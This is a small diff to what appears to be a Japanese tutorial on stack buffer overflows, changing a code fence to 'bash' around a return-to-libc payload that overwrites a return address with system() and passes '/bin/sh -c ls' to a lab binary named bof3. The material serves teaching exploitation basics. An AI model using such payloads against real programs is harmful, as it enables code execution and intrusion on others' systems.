@@ -23,6 +23,6 @@ buffer変数のスタック|AAAA|何かしらの処理aアドレスでsystem関�
 何かしらの処理b|0x0804a060(buffer変数のアドレス)|system関数の引数として渡される
 
 ↓
-```
+``` bash
 $echo -e '/bin/sh -c ls #AAAAAAAAAAAAAAAAAAAAAAAAAAAAA\x00\x92\xe1\xb7BBBB\x60\xa0\x04\x08'|./bof3
 ```
